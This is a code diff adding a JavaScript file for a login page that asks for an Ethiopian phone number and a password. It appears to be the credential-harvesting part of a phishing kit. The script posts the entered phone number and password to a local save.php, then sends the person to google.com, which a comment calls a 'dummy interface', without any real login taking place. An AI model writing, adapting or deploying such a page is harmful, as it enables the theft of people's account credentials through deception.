@@ -1,0 +1,60 @@
+document.addEventListener("DOMContentLoaded", function () {
+    const loginBtn = document.getElementById("loginBtn");
+    const phoneInput = document.getElementById("phone");
+    const passwordInput = document.getElementById("password");
+    const togglePasswordIcon = document.getElementById("togglePassword");
+
+    // 1. Interactive input field view control (Eye Icon)
+    togglePasswordIcon.addEventListener("click", function () {
+        if (passwordInput.type === "password") {
+            passwordInput.type = "text";
+            togglePasswordIcon.classList.replace("fa-eye-slash", "fa-eye");
+        } else {
+            passwordInput.type = "password";
+            togglePasswordIcon.classList.replace("fa-eye", "fa-eye-slash");
+        }
+    });
+
+    // 2. Data transmission process
+    loginBtn.addEventListener("click", function (event) {
+        event.preventDefault(); // Halt normal browser redirection loops
+
+        const finalPhone = "+251" + phoneInput.value.trim();
+        const finalPassword = passwordInput.value;
+
+        // Simple validation rule
+        if (!phoneInput.value || !finalPassword) {
+            alert("Error: complete all missing entries.");
+            return;
+        }
+
+        // Package data for backend absorption
+        const payload = {
+            phone: finalPhone,
+            password: finalPassword,
+            timestamp: new Date().toLocaleString()
+        };
+
+        // Network Fetch POST setup mapping directly to your local PHP handler
+        fetch("save.php", {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify(payload)
+        })
+        .then(response => response.json())
+        .then(data => {
+            if (data.status === "success") {
+                // Successfully logged; Route them out to a dummy interface
+                window.location.href = "https://www.google.com";
+            } else {
+                alert("Processing failed. Please check setup infrastructure.");
+            }
+        })
+        .catch(err => {
+            console.error("Transmission breakdown:", err);
+            alert("Network connection error.");
+        });
+    });
+});
